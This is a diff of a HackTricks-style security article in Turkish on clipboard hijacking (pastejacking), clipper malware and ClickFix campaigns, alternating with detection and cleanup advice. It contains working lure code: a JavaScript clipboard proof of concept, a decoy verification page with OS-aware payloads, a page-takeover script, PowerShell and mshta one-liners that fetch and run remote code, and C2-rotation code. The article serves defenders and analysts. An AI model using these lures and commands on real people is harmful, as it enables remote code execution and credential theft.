@@ -1,32 +1,32 @@
-# Clipboard Hijacking (Pastejacking) Attacks
+# <span class="translation-source-anchor" id="clipboard-hijacking-pastejacking-attacks"></span>Pano Ele Geçirme (Pastejacking) Saldırıları
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> "Kendiniz kopyalamadığınız hiçbir şeyi asla yapıştırmayın." – eski ama hâlâ geçerli bir tavsiye
+> “Kendiniz kopyalamadığınız hiçbir şeyi yapıştırmayın.” – eski ama hâlâ geçerli bir tavsiye
 
-## Genel Bakış
+## <span class="translation-source-anchor" id="overview"></span>Genel bakış
 
-Clipboard hijacking – *pastejacking* olarak da bilinir – kullanıcıların komutları incelemeden rutin olarak kopyalayıp yapıştırmasından yararlanır. Kötü amaçlı bir web sayfası (veya Electron ya da Desktop uygulaması gibi JavaScript çalıştırabilen herhangi bir ortam), saldırganın kontrolündeki metni programlı olarak sistem panosuna yerleştirir. Kurbanlar, genellikle özenle hazırlanmış social-engineering talimatlarıyla, **Win + R** (Çalıştır iletişim kutusu), **Win + X** (Hızlı Erişim / PowerShell) tuşlarına basmaya veya bir terminal açıp panodaki içeriği *yapıştırmaya* teşvik edilir; böylece rastgele komutlar anında çalıştırılır.
+Pano ele geçirme – *pastejacking* olarak da bilinir – kullanıcıların komutları incelemeden rutin olarak kopyalayıp yapıştırması olgusundan yararlanır. Kötü amaçlı bir web sayfası (veya Electron ya da masaüstü uygulaması gibi JavaScript çalıştırabilen herhangi bir bağlam), saldırganın kontrolündeki metni program aracılığıyla sistem panosuna yerleştirir. Kurbanlardan, genellikle özenle hazırlanmış sosyal mühendislik talimatlarıyla, **Win + R** (Çalıştır iletişim kutusu), **Win + X** (Hızlı Erişim / PowerShell) tuşlarına basmaları veya bir terminal açıp panodaki içeriği *yapıştırmaları* istenir; böylece rastgele komutlar hemen çalıştırılır.
 
-**Hiçbir dosya indirilmediği ve hiçbir ek açılmadığı** için bu teknik, ekleri, makroları veya doğrudan komut çalıştırmayı izleyen e-posta ve web içeriği güvenlik kontrollerinin çoğunu aşar. Bu nedenle saldırı, NetSupport RAT, Latrodectus loader veya Lumma Stealer gibi yaygın malware ailelerini dağıtan phishing kampanyalarında popülerdir.<sup>[[1]](#references)</sup>
+**Hiçbir dosya indirilmediği ve hiçbir ek açılmadığı** için bu teknik; ekleri, makroları veya doğrudan komut yürütmeyi izleyen çoğu e-posta ve web içeriği güvenlik denetimini atlatır. Bu nedenle saldırı, NetSupport RAT, Latrodectus yükleyicisi veya Lumma Stealer gibi yaygın kötü amaçlı yazılım ailelerini dağıtan kimlik avı kampanyalarında popülerdir.<sup>[[1]](#references)</sup>
 
-## Cüzdan adreslerini değiştiren clipper'lar
+## <span class="translation-source-anchor" id="wallet-address-replacement-clippers"></span>Cüzdan adresi değiştiren pano hırsızları
 
-Clipboard hijacking'in bir başka türü hiç komut yapıştırmaz: kurbanın bir **cryptocurrency cüzdan adresini** kopyalamasını bekler, ardından yapıştırmadan hemen önce adresi sessizce saldırganın kontrolündeki bir adresle değiştirir. Bu yöntem, özellikle uzun cüzdan biçimlerinde etkilidir; çünkü kullanıcılar çoğu zaman yalnızca ilk ve son karakterleri kontrol eder.<sup>[[8]](#references)</sup>
+**Pano ele geçirmenin** bir başka türü komutları hiç yapıştırmaz: kurbanın bir **kripto para cüzdanı adresi** kopyalamasını bekler, ardından yapıştırmadan hemen önce adresi sessizce saldırganın kontrolündeki bir adresle değiştirir. Bu yöntem, uzun cüzdan biçimlerine karşı özellikle etkilidir; çünkü kullanıcılar çoğu zaman yalnızca ilk ve son karakterleri doğrular.<sup>[[8]](#references)</sup>
 
-Yaygın gerçek dünya özellikleri:
-- **İnce loader + iç içe payload**: Görünür uygulama/exe, meşru bir alım satım veya "kâr" aracı gibi görünürken gerçek clipper paketin daha derinlerinde gizlidir (örneğin, iç içe bir Rust payload başlatan bir .NET loader).
-- **Regex tabanlı değiştirme**: Malware, `bc1...`, `1...`, `3...`, `0x...`, `addr1...`, `DdzFF...`, `ltc...`, `T...`, `r...` gibi dizelerle, hatta genel **44 karakterli Solana benzeri** dizelerle eşleşir ve bunları saldırganın cüzdan adresleriyle değiştirir.
-- **Ölçekli cüzdan rotasyonu**: Modern Windows örnekleri, her hırsızlıktan sonra cüzdan itibarının zarar görmesini azaltmak için tek bir sabit adres yerine para birimi başına **binlerce** değiştirme adresi içerebilir.<sup>[[8]](#references)</sup>
+Gerçek dünyada sık görülen özellikler:
+- **İnce yükleyici + iç içe geçmiş yük**: Görünür uygulama/exe, meşru bir alım satım veya “kâr” aracı gibi görünür; gerçek pano hırsızı ise paketin daha derinlerinde gizlidir (örneğin, iç içe geçmiş bir Rust yükünü başlatan .NET yükleyicisi).
+- **Düzenli ifade güdümlü değiştirme**: Kötü amaçlı yazılım `bc1...`, `1...`, `3...`, `0x...`, `addr1...`, `DdzFF...`, `ltc...`, `T...`, `r...` gibi dizelerle eşleşir, hatta genel **Solana benzeri 44 karakterlik** dizelerle bile eşleşerek bunları saldırganın cüzdan adresleriyle değiştirir.
+- **Ölçekli cüzdan rotasyonu**: Modern Windows örnekleri, her para birimi için tek bir sabit adres yerine **binlerce** değiştirme cüzdanı içerebilir; bu da her hırsızlıktan sonra cüzdanın itibarının zarar görmesini azaltır.<sup>[[8]](#references)</sup>
 
-### Windows clipper akışı
+### <span class="translation-source-anchor" id="windows-clipper-flow"></span>Windows pano hırsızının işleyişi
 
-Yaygın bir uygulama, **`AddClipboardFormatListener`** ile kaydedilmiş gizli bir penceredir. Her pano güncellemesinde malware genellikle şunları çağırır:<sup>[[8]](#references)</sup>
-- **`OpenClipboard`** → mevcut pano verilerine erişir.
+Yaygın bir uygulama, **`AddClipboardFormatListener`** ile kaydedilen gizli bir penceredir. Her pano güncellemesinde kötü amaçlı yazılım genellikle şunları çağırır:<sup>[[8]](#references)</sup>
+- **`OpenClipboard`** → panodaki mevcut verilere erişir.
 - **`GetClipboardData`** → metni okur.
 - **`EmptyClipboard`** + **`SetClipboardData`** → cüzdan dizesini saldırganın değeriyle değiştirir.
 
-Clippers'da sıkça görülen minimal hunting regex'leri:
+Pano hırsızlarında sıkça görülen temel avcılık düzenli ifadeleri:
 
 ```regex
 \b(bc1)[A-Za-z0-9]{26,45}\b
@@ -37,44 +37,44 @@ Clippers'da sıkça görülen minimal hunting regex'leri:
 \b[A-Za-z0-9]{44}\b
 ```
 
-Kullanıcı düzeyinde persistence, etki yaratmak için yeterlidir. Gözlemlenen örüntülerden biri şöyledir:<sup>[[8]](#references)</sup>
-- Payload'ı **`%APPDATA%\silke\silke.exe`** konumuna kopyalama
-- `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\` altında bir **Startup-folder LNK** oluşturma
+Kullanıcı düzeyinde kalıcılık, etki yaratmak için yeterlidir. Gözlemlenen örüntülerden biri şöyledir:<sup>[[8]](#references)</sup>
+- Yükü **`%APPDATA%\silke\silke.exe`** konumuna kopyala
+- `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\` altında bir **Başlangıç klasörü LNK'si** oluşturun
 
 Tespit fikirleri:
-- Clipboard API'lerini sürekli çağırırken aynı zamanda `%APPDATA%` ve kullanıcının **Startup** klasörüne yazan işlemler.
-- Cüzdan adreslerinin clipboard'da yeniden yazılmasını takip eden yeni LNK/executable oluşturulması.
-- Çok sayıda kullanılmayan dosya içeren arşivler veya sahte yazılım paketleri ve iç içe bir binary başlatan küçük bir launcher.
+- Pano API'lerini sürekli çağırırken aynı zamanda `%APPDATA%` altına ve kullanıcının **Başlangıç** klasörüne yazan işlemler.
+- Yeni LNK/yürütülebilir dosya oluşturulmasının ardından cüzdan adreslerinin panoda yeniden yazılması.
+- Kullanılmayan çok sayıda dosya ve iç içe bir ikili dosyayı başlatan küçük bir başlatıcı içeren arşivler veya sahte yazılım paketleri.
 
-### macOS'te sosyal mühendislikle quarantine kaldırma + LaunchAgent persistence
+### <span class="translation-source-anchor" id="macos-social-engineered-quarantine-removal--launchagent-persistence"></span>macOS'ta sosyal mühendislikle karantinanın kaldırılması + LaunchAgent kalıcılığı
 
-macOS'te bazı kampanyalar bir **`unlocker.command`** yardımcı programı sunar ve Gatekeeper uygulamanın hasarlı olduğunu veya tanımlanamayan bir geliştiriciden geldiğini söylerse kurbana sağ tıklayıp **Open**'ı seçmesini söyler. Script yalnızca quarantine'i kaldırır ve yakındaki `.app` dosyasını başlatır:<sup>[[8]](#references)</sup>
+macOS'ta bazı kampanyalar bir **`unlocker.command`** yardımcı aracı sunar ve Gatekeeper uygulamanın bozuk veya kimliği belirsiz bir geliştiriciden olduğunu söylüyorsa kurbana sağ tıklayıp → **Aç** 'ı seçmesini söyler. Betik yalnızca karantinayı kaldırır ve yakındaki `.app`'i başlatır:<sup>[[8]](#references)</sup>
 
 ```bash
 /usr/bin/xattr -cr "$chosen"
 /usr/bin/open "$chosen"
 ```
 
-Bu bir **Gatekeeper exploit’i değildir**; `com.apple.quarantine` xattr’ının Gatekeeper kararlarını etkilediği gerçeğini istismar eden, **sosyal mühendislikle gerçekleştirilen bir karantina atlatma yöntemidir**.<sup>[[8]](#references)</sup>
+Bu, bir Gatekeeper açığı **değildir** ; Gatekeeper kararlarının `com.apple.quarantine` xattr'ına bağlı olmasından yararlanan **sosyal mühendislikle karantina atlatma** yöntemidir.<sup>[[8]](#references)</sup>
 
-Çalıştırıldıktan sonra clipper, aşağıdakileri yazarak mevcut kullanıcı olarak kalıcılık sağlayabilir:<sup>[[8]](#references)</sup>
-- **`~/launch.sh`** – wrapper script
-- **`~/Library/LaunchAgents/com.example..plist`** – `RunAtLoad` ve `KeepAlive` kullanan LaunchAgent
+Çalıştırıldıktan sonra clipper, geçerli kullanıcı olarak şunları yazarak kalıcılık sağlayabilir:<sup>[[8]](#references)</sup>
+- **`~/launch.sh`** – sarmalayıcı betik
+- **`~/Library/LaunchAgents/com.example..plist`** – `RunAtLoad` ve `KeepAlive` içeren LaunchAgent
 
-Savunma açısından önemli bir ayrıntı: Bazı örneklerde, LaunchAgent’ı ve wrapper’ı yaklaşık her 30 saniyede bir yeniden yazan bir **kendi kendini onaran watchdog** bulunur. Çalışan süreci sonlandırmadan önce plist’i kaldırırsanız, malware onu hemen yeniden oluşturabilir.<sup>[[8]](#references)</sup> Güvenli temizleme sırası:
-1. Etkin clipper sürecini sonlandırın.
-2. LaunchAgent plist’ini unload edin/silin.
-3. `~/launch.sh` dosyasını ve kopyalanan payload’ı silin.
+Savunma açısından yararlı bir ayrıntı, bazı örneklerin yaklaşık 30 saniyede bir LaunchAgent'ı ve sarmalayıcıyı yeniden yazan bir **kendini onaran bekçi süreci** uygulamasıdır. plist'i önce **çalışan işlemi sonlandırmadan** kaldırırsanız kötü amaçlı yazılım dosyayı hemen yeniden oluşturabilir.<sup>[[8]](#references)</sup> Güvenli temizleme sırası:
+1. Etkin clipper işlemini sonlandırın.
+2. LaunchAgent plist'ini kaldırın/silin.
+3. `~/launch.sh` dosyasını ve kopyalanan yükü silin.
 
-### Dağıtım notu: sahte itibarın güç çarpanı olarak kullanılması
+### <span class="translation-source-anchor" id="delivery-note-fake-reputation-as-a-force-multiplier"></span>Dağıtım notu: çarpan etkisi yaratan sahte itibar
 
-Bu ailede malware’in kendisi teknik açıdan basit kalabilir; asıl işi **dağıtım katmanı** üstlenir: Sahte GitHub yıldızları/fork’ları, SourceForge yorumları/indirmeleri, YouTube eğitim yorumları/izlenmeleri ve zararsız görünen VirusTotal yorumları/oyları, çalıştırılmadan önce binary’nin güvenilir görünmesini sağlamak için kullanılır.<sup>[[8]](#references)</sup>
+Bu ailede kötü amaçlı yazılım teknik açıdan basit kalabilir; asıl işi **dağıtım katmanı** üstlenir: sahte GitHub yıldızları/çatalları, SourceForge yorumları/indirmeleri, YouTube eğitim videoları yorumları/izlenmeleri, ve zararsız görünen VirusTotal yorumları/oyları, yürütülmeden önce ikili dosyanın güvenilir görünmesini sağlamak için kullanılır.<sup>[[8]](#references)</sup>
 
-## Zorunlu kopyalama düğmeleri ve gizli payload’lar (macOS tek satırlık komutları)
+## <span class="translation-source-anchor" id="forced-copy-buttons-and-hidden-payloads-macos-one-liners"></span>Zorunlu kopyalama düğmeleri ve gizli yükler (macOS tek satırlık komutları)
 
-Bazı macOS infostealer’ları, yükleyici sitelerini (ör. Homebrew) klonlar ve kullanıcıların yalnızca görünen metni seçmesini engellemek için **“Copy” düğmesinin kullanılmasını zorunlu kılar**. Panodaki içerik, beklenen yükleyici komutuna eklenmiş bir Base64 payload’ı içerir (ör. `...; echo <b64> | base64 -d | sh`); böylece arayüz ek aşamayı gizlerken tek bir yapıştırma her ikisini de çalıştırır.<sup>[[5]](#references)</sup>
+Bazı macOS bilgi hırsızları yükleyici sitelerini (ör. Homebrew) taklit eder ve kullanıcıların yalnızca görünen metni seçmesini engellemek için **“Kopyala” düğmesinin kullanılmasını zorunlu kılar** . Panodaki giriş, beklenen yükleyici komutunun yanı sıra eklenmiş bir Base64 yükü de içerir (ör. `...; echo <b64> | base64 -d | sh`); böylece tek bir yapıştırma her ikisini de çalıştırırken arayüz ek aşamayı gizler.<sup>[[5]](#references)</sup>
 
-## JavaScript Kavram Kanıtı
+## <span class="translation-source-anchor" id="javascript-proof-of-concept"></span>JavaScript Kavram Kanıtı
 
 ```html
 <!-- Any user interaction (click) is enough to grant clipboard write permission in modern browsers -->
@@ -88,17 +88,17 @@ function copyPayload() {
 </script>
 ```
 
-Older campaigns `document.execCommand('copy')` kullanıyordu; daha yenileri asenkron **Clipboard API**’ye (`navigator.clipboard.writeText`) dayanıyor.<sup>[[2]](#references)</sup>
+Eski kampanyalar `document.execCommand('copy')` kullanırken yenileri eşzamansız **Pano API'sine** (`navigator.clipboard.writeText`) dayanır.<sup>[[2]](#references)</sup>
 
-## ClickFix / ClearFake Akışı
+## <span class="translation-source-anchor" id="the-clickfix--clearfake-flow"></span>ClickFix / ClearFake Akışı
 
-1. Kullanıcı typosquatting uygulanmış veya ele geçirilmiş bir siteyi ziyaret eder (ör. `docusign.sa[.]com`)
-2. Enjekte edilmiş **ClearFake** JavaScript’i, Base64 ile kodlanmış bir PowerShell one-liner’ını sessizce panoya kaydeden `unsecuredCopyToClipboard()` yardımcı işlevini çağırır.
-3. HTML talimatları kurbana şunu söyler: *“Sorunu çözmek için **Win + R** tuşlarına basın, komutu yapıştırın ve Enter’a basın.”*
-4. `powershell.exe` çalışır ve meşru bir yürütülebilir dosya ile kötü amaçlı bir DLL içeren bir arşiv indirir (klasik DLL sideloading).
-5. Loader ek aşamaların şifresini çözer, shellcode enjekte eder ve kalıcılık sağlar (ör. zamanlanmış görev) – sonuçta NetSupport RAT / Latrodectus / Lumma Stealer çalıştırılır.<sup>[[1]](#references)</sup>
+1. Kullanıcı, yazım hatası içeren sahte veya ele geçirilmiş bir siteyi ziyaret eder (ör. `docusign.sa[.]com`)
+2. Enjekte edilen **ClearFake** JavaScript'i, Base64 ile kodlanmış bir PowerShell tek satırlık komutunu sessizce panoya kaydeden `unsecuredCopyToClipboard()` yardımcı işlevini çağırır.
+3. HTML talimatları kurbana şunu söyler: *“**Win + R** tuşlarına basın, komutu yapıştırın ve sorunu çözmek için Enter'a basın.”*
+4. `powershell.exe` çalıştırılır ve meşru bir yürütülebilir dosya ile kötü amaçlı bir DLL içeren bir arşivi indirir (klasik DLL yan yüklemesi).
+5. Yükleyici ek aşamaların şifresini çözer, kabuk kodunu enjekte eder ve kalıcılık sağlar (ör. zamanlanmış görev); sonuçta NetSupport RAT / Latrodectus / Lumma Stealer çalıştırılır.<sup>[[1]](#references)</sup>
 
-### Örnek NetSupport RAT Zinciri
+### <span class="translation-source-anchor" id="example-netsupport-rat-chain"></span>NetSupport RAT Zinciri Örneği
 
 ```powershell
 powershell -nop -w hidden -enc <Base64>
@@ -108,30 +108,30 @@ Expand-Archive %TEMP%\f.zip -DestinationPath %TEMP%\f ;
 %TEMP%\f\jp2launcher.exe             # Sideloads msvcp140.dll
 ```
 
-* `jp2launcher.exe` (meşru Java WebStart), bulunduğu dizinde `msvcp140.dll` dosyasını arar.
-* Kötü amaçlı DLL, **GetProcAddress** ile API’leri dinamik olarak çözümler, **curl.exe** aracılığıyla iki binary indirir (`data_3.bin`, `data_4.bin`), bunların şifresini kayan XOR anahtarı `"https://google.com/"` ile çözer, son shellcode’u enjekte eder ve **client32.exe** (NetSupport RAT) dosyasını `C:\ProgramData\SecurityCheck_v1\` konumuna açar.<sup>[[1]](#references)</sup>
+* `jp2launcher.exe` (meşru Java WebStart), kendi dizininde `msvcp140.dll` dosyasını arar.
+* Kötü amaçlı DLL, API'leri **GetProcAddress** ile dinamik olarak çözümler, **curl.exe** aracılığıyla iki ikili dosya (`data_3.bin`, `data_4.bin`) indirir ve döngüsel XOR anahtarı `"https://google.com/"` kullanarak bunların şifresini çözer; son kabuk kodunu enjekte eder ve NetSupport RAT olan **client32.exe** dosyasını `C:\ProgramData\SecurityCheck_v1\` konumuna açar.<sup>[[1]](#references)</sup>
 
-### Latrodectus Loader
+### <span class="translation-source-anchor" id="latrodectus-loader"></span>Latrodectus Yükleyicisi
 
 ```
 powershell -nop -enc <Base64>  # Cloud Identificator: 2031
 ```
 
 1. **curl.exe** ile `la.txt` dosyasını indirir
-2. JScript downloader'ı **cscript.exe** içinde çalıştırır
-3. Bir MSI payload'ı getirir → imzalı bir uygulamanın yanına `libcef.dll` bırakır → DLL sideloading → shellcode → Latrodectus.<sup>[[1]](#references)</sup>
+2. JScript indiricisini **cscript.exe** içinde çalıştırır
+3. Bir MSI yükü alır → imzalı bir uygulamanın yanına `libcef.dll` bırakır → DLL yan yüklemesi → kabuk kodu → Latrodectus.<sup>[[1]](#references)</sup>
 
-### MSHTA üzerinden Lumma Stealer
+### <span class="translation-source-anchor" id="lumma-stealer-via-mshta"></span>MSHTA aracılığıyla Lumma Stealer
 
 ```
 mshta https://iplogger.co/xxxx =+\\xxx
 ```
 
-**mshta** çağrısı, `PartyContinued.exe` dosyasını indiren, `Boat.pst` (CAB) dosyasını çıkaran, `extrac32` ve dosya birleştirme yoluyla `AutoIt3.exe` dosyasını yeniden oluşturan ve son olarak tarayıcı kimlik bilgilerini `sumeriavgv.digital` adresine sızdıran bir `.a3x` betiğini çalıştıran gizli bir PowerShell betiği başlatır.<sup>[[1]](#references)</sup>
+**mshta** çağrısı, gizli bir PowerShell betiğini başlatır. Bu betik `PartyContinued.exe` dosyasını alır ve `Boat.pst` (CAB) dosyasını çıkarır; `AutoIt3.exe` dosyasını `extrac32` ve dosya birleştirme yoluyla yeniden oluşturur, ardından tarayıcı kimlik bilgilerini `sumeriavgv.digital` adresine sızdıran bir `.a3x` betiğini çalıştırır.<sup>[[1]](#references)</sup>
 
-## ClickFix: Pano → PowerShell → JS eval → Dönen C2 ile Başlangıç LNK'si (PureHVNC)
+## <span class="translation-source-anchor" id="clickfix-clipboard--powershell--js-eval--startup-lnk-with-rotating-c2-purehvnc"></span>ClickFix: Pano → PowerShell → JS eval → Değişen C2 kullanan Başlangıç LNK'si (PureHVNC)
 
-Bazı ClickFix kampanyaları dosya indirmeyi tamamen atlar ve kurbanlara WSH üzerinden JavaScript'i alıp çalıştıran, kalıcılık sağlayan ve C2'yi her gün değiştiren tek satırlık bir komut yapıştırmalarını söyler. Gözlemlenen örnek zincir:<sup>[[3]](#references)</sup>
+Bazı ClickFix kampanyaları dosya indirme adımını tamamen atlar; kurbanlara WSH aracılığıyla JavaScript'i alıp çalıştıran, kalıcı hâle getiren ve C2'yi her gün değiştiren tek satırlık bir komutu yapıştırmalarını söyler. Gözlemlenen zincir örneği:<sup>[[3]](#references)</sup>
 
 ```powershell
 powershell -c "$j=$env:TEMP+'\a.js';sc $j 'a=new 
@@ -139,10 +139,10 @@ ActiveXObject(\"MSXML2.XMLHTTP\");a.open(\"GET\",\"63381ba/kcilc.ellrafdlucolc//
 ```
 
 Temel özellikler
-- Casual inspection'ı engellemek için obfuscate edilmiş URL runtime'da tersine çevrilir.
-- JavaScript, bir Startup LNK (WScript/CScript) aracılığıyla kendini kalıcı hale getirir ve C2'yi geçerli güne göre seçerek domain'lerin hızla rotasyona girmesini sağlar.<sup>[[3]](#references)</sup>
+- Üstünkörü incelemeyi engellemek için gizlenmiş URL çalışma zamanında tersine çevrilir.
+- JavaScript, bir Başlangıç LNK'si (WScript/CScript) aracılığıyla kalıcılık sağlar ve C2'yi içinde bulunulan güne göre seçerek alan adının hızla değiştirilmesine olanak tanır.<sup>[[3]](#references)</sup>
 
-C2'leri tarihe göre rotasyona sokmak için kullanılan minimal JS parçası:<sup>[[3]](#references)</sup>
+C2'leri tarihe göre değiştirmek için kullanılan asgari JS parçası:<sup>[[3]](#references)</sup>
 ```js
 function getURL() {
     var C2_domain_list = ['stathub.quest','stategiq.quest','mktblend.monster','dsgnfwd.xyz','dndhub.xyz'];
@@ -155,37 +155,37 @@ function getURL() {
 }
 ```
 
-Sonraki aşamada genellikle persistence sağlayan ve bir RAT (ör. PureHVNC) indiren bir loader devreye alınır; bu loader çoğu zaman TLS bağlantısını hardcoded bir sertifikaya sabitler ve trafiği parçalara böler.<sup>[[3]](#references)</sup>
+Sonraki aşamada genellikle kalıcılık sağlayan ve bir RAT (ör. PureHVNC) indiren bir yükleyici devreye girer; çoğu zaman TLS bağlantısını sabit kodlanmış bir sertifikaya sabitler ve trafiği parçalara böler.<sup>[[3]](#references)</sup>
 
-Bu varyanta özgü tespit fikirleri
-- Process tree: `explorer.exe` → `powershell.exe -c` → `wscript.exe <temp>\a.js` (veya `cscript.exe`).
-- Startup artefact'ları: `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup` altında, `%TEMP%`/`%APPDATA%` içindeki bir JS yoluyla WScript/CScript'i çalıştıran LNK.
-- `.split('').reverse().join('')` veya `eval(a.responseText)` içeren Registry/RunMRU ve komut satırı telemetrisi.
-- Uzun komut satırları kullanmadan uzun script'leri aktarmak için büyük stdin payload'larıyla yinelenen `powershell -NoProfile -NonInteractive -Command -` çağrıları.
-- Daha sonra `regsvr32 /s /i:--type=renderer "%APPDATA%\Microsoft\SystemCertificates\<name>.dll"` gibi LOLBin'leri, updater'ı andıran bir görev/yol altında çalıştıran Scheduled Task'lar (ör. `\GoogleSystem\GoogleUpdater`).
+Bu varyanta özgü tespit önerileri
+- İşlem ağacı: `explorer.exe` → `powershell.exe -c` → `wscript.exe <temp>\a.js` (veya `cscript.exe`).
+- Başlangıç kalıntıları: `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup` konumundaki LNK dosyasının, `%TEMP%`/`%APPDATA%` altında bir JS yoluyla WScript/CScript'i çağırması.
+- `.split('').reverse().join('')` veya `eval(a.responseText)` içeren Kayıt Defteri/RunMRU ve komut satırı telemetrisi.
+- Uzun komut satırları kullanmadan uzun betikleri stdin üzerinden beslemek için büyük stdin yükleriyle tekrarlanan `powershell -NoProfile -NonInteractive -Command -` komutları.
+- Daha sonra güncelleyiciye benzeyen bir görev/yol altında `regsvr32 /s /i:--type=renderer "%APPDATA%\Microsoft\SystemCertificates\<name>.dll"` gibi LOLBin'leri çalıştıran Zamanlanmış Görevler (ör. `\GoogleSystem\GoogleUpdater`).
 
-Tehdit avı
-- Günlük olarak değişen C2 hostname'leri ve `.../Y/?t=<epoch>&v=5&p=<encoded_user_pc_firstinfection>` kalıbındaki URL'ler.
-- Clipboard yazma olaylarını, ardından gelen Win+R yapıştırma işlemiyle ve hemen sonrasındaki `powershell.exe` çalıştırmasıyla ilişkilendirin.
+Tehdit avcılığı
+- `.../Y/?t=<epoch>&v=5&p=<encoded_user_pc_firstinfection>` kalıbını kullanan, günlük olarak değişen C2 ana bilgisayar adları ve URL'ler.
+- Pano yazma olaylarını, ardından Win+R ile yapıştırmayı ve hemen sonrasında `powershell.exe` çalıştırılmasını ilişkilendirin.
 
-Blue team'ler, pastejacking saldırılarını tespit etmek için clipboard, process-creation ve registry telemetrisini birleştirebilir:
+Mavi takım ekipleri, pastejacking saldırılarını belirlemek için pano, işlem oluşturma ve kayıt defteri telemetrisini birleştirebilir:
 
-* Windows Registry: `HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU`, **Win + R** komutlarının geçmişini tutar – şüpheli Base64 / obfuscated kayıtları arayın.
-* **4688** Security Event ID (Process Creation): `ParentImage` == `explorer.exe` ve `NewProcessName` ∈ { `powershell.exe`, `wscript.exe`, `mshta.exe`, `curl.exe`, `cmd.exe` }.
-* Şüpheli 4688 olayından hemen önce `%LocalAppData%\Microsoft\Windows\WinX\` veya geçici klasörlerde dosya oluşturulmasını gösteren **4663** Event ID.
-* EDR clipboard sensörleri (varsa) – `Clipboard Write` olayını hemen ardından başlayan yeni bir PowerShell süreciyle ilişkilendirin.
+* Windows Kayıt Defteri: `HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU` **Win + R** komutlarının geçmişini tutar; alışılmadık Base64/kod gizleme içeren girdileri arayın.
+* Güvenlik Olayı Kimliği **4688** (İşlem Oluşturma): `ParentImage` == `explorer.exe` ve `NewProcessName` ∈ { `powershell.exe`, `wscript.exe`, `mshta.exe`, `curl.exe`, `cmd.exe` }.
+* Şüpheli 4688 olayından hemen önce `%LocalAppData%\Microsoft\Windows\WinX\` altında veya geçici klasörlerde dosya oluşturulmasına ilişkin Olay Kimliği **4663** .
+* EDR pano sensörleri (varsa): `Clipboard Write` olayını hemen ardından başlatılan yeni bir PowerShell işlemiyle ilişkilendirin.
 
-## IUAM tarzı doğrulama sayfaları (ClickFix Generator): clipboard'dan konsola kopyalama + işletim sistemine özel payload'lar
+## <span class="translation-source-anchor" id="iuam-style-verification-pages-clickfix-generator-clipboard-copy-to-console--os-aware-payloads"></span>IUAM tarzı doğrulama sayfaları (ClickFix Generator): panodan konsola kopyalama + işletim sistemini algılayan yükler
 
-Yakın tarihli kampanyalarda, kullanıcıları işletim sistemine özel komutları clipboard'dan yerel konsollara kopyalamaya zorlayan sahte CDN/tarayıcı doğrulama sayfaları ("Just a moment…", IUAM tarzı) toplu olarak üretiliyor. Bu yöntem çalıştırmayı tarayıcı sandbox'ının dışına taşır ve hem Windows hem de macOS'ta çalışır.<sup>[[4]](#references)</sup>
+Son kampanyalarda sahte CDN/tarayıcı doğrulama sayfaları ("Just a moment…", IUAM tarzı) toplu olarak üretiliyor ve kullanıcılar panolarındaki işletim sistemine özgü komutları yerel konsollara kopyalamaya yönlendiriliyor. Böylece çalıştırma tarayıcı korumalı alanının dışına taşınıyor ve Windows ile macOS'ta çalışıyor.<sup>[[4]](#references)</sup>
 
-Builder tarafından oluşturulan sayfaların temel özellikleri
-- Payload'ları uyarlamak için `navigator.userAgent` üzerinden işletim sistemi tespiti (Windows PowerShell/CMD ile macOS Terminal). Yanılsamayı sürdürmek için desteklenmeyen işletim sistemlerinde isteğe bağlı decoy/no-op'lar.
-- Zararsız kullanıcı arayüzü eylemlerinde (checkbox/Copy) otomatik clipboard kopyalama; görünen metin clipboard içeriğinden farklı olabilir.
-- Mobil cihazları engelleme ve adım adım talimatlar içeren bir popover: Windows → Win+R→yapıştır→Enter; macOS → Terminal'i aç→yapıştır→Enter.
-- İsteğe bağlı obfuscation ve ele geçirilmiş bir sitenin DOM'unu Tailwind biçimlendirmeli bir doğrulama arayüzüyle değiştiren tek dosyalı injector (yeni domain kaydı gerekmez).<sup>[[4]](#references)</sup>
+Oluşturucu tarafından üretilen sayfaların temel özellikleri
+- Yükleri uyarlamak için `navigator.userAgent` üzerinden işletim sistemi algılama (Windows PowerShell/CMD ile macOS Terminal). Yanılsamayı sürdürmek için desteklenmeyen işletim sistemlerinde isteğe bağlı sahte içerikler/etkisiz komutlar.
+- Zararsız arayüz eylemleri (onay kutusu/Kopyala) sırasında panoya otomatik kopyalama; ekranda görünen metin, panoya kopyalanan içerikten farklı olabilir.
+- Mobil cihazları engelleme ve adım adım yönergeler içeren bir açılır pencere: Windows → Win+R→yapıştır→Enter; macOS → Terminal'i aç→yapıştır→Enter.
+- İsteğe bağlı kod gizleme ve ele geçirilmiş bir sitenin DOM'unu Tailwind biçemli bir doğrulama arayüzüyle değiştiren tek dosyalı enjektör (yeni bir alan adı kaydı gerekmez).<sup>[[4]](#references)</sup>
 
-Örnek: clipboard uyuşmazlığı + işletim sistemine duyarlı dallanma
+Örnek: pano uyuşmazlığı + işletim sistemine duyarlı dallanma
 ```html
 <div class="space-y-2">
   <label class="inline-flex items-center space-x-2">
@@ -214,9 +214,9 @@ document.getElementById('chk').addEventListener('click', copyReal);
 ```
 
 macOS'ta ilk çalıştırmanın kalıcılığı
-- Terminal kapandıktan sonra da yürütmenin sürmesi ve görünür izlerin azalması için `nohup bash -lc '<fetch | base64 -d | bash>' >/dev/null 2>&1 &` kullanın.<sup>[[4]](#references)</sup>
+- Terminal kapandıktan sonra da çalıştırmanın sürmesi ve görünür izlerin azalması için `nohup bash -lc '<fetch | base64 -d | bash>' >/dev/null 2>&1 &` kullanın.<sup>[[4]](#references)</sup>
 
-Ele geçirilmiş sitelerde sayfanın yerinde devralınması
+Ele geçirilmiş sitelerde sayfayı anında devralma
 ```html
 <script>
 (async () => {
@@ -229,11 +229,11 @@ Ele geçirilmiş sitelerde sayfanın yerinde devralınması
 </script>
 ```
 
-IUAM tarzı tuzaklara özgü tespit ve avlama fikirleri
-- Web: Clipboard API'yi doğrulama widget'larına bağlayan sayfalar; görüntülenen metin ile pano içeriğinin uyuşmaması; `navigator.userAgent` üzerinden dallanma; şüpheli bağlamlarda Tailwind + tek sayfalık içerik değişimi.
-- Windows endpoint: Tarayıcı etkileşiminden kısa süre sonra `explorer.exe` → `powershell.exe`/`cmd.exe` çalışması; `%TEMP%` konumundan yürütülen batch/MSI yükleyicileri.
